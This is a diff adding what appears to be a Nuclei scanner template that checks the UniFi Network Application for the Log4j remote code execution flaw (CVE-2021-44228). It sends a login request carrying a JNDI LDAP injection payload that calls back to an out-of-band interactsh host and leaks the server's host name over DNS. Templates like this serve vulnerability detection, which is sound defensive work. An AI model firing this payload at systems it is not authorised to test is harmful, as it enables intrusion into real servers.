@@ -1,0 +1,44 @@
+id: unifi-network-log4j-rce
+info:
+  name: UniFi Network Application - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - log4j
+  - ubnt
+  - unifi
+  - oast
+  - jndi
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /api/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json; charset=utf-8
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/manage/account/login?redirect=%2Fmanage
+
+
+    {"username":"user","password":"pass","remember":"${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.postdata.{{interactsh-url}}}","strict":true}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
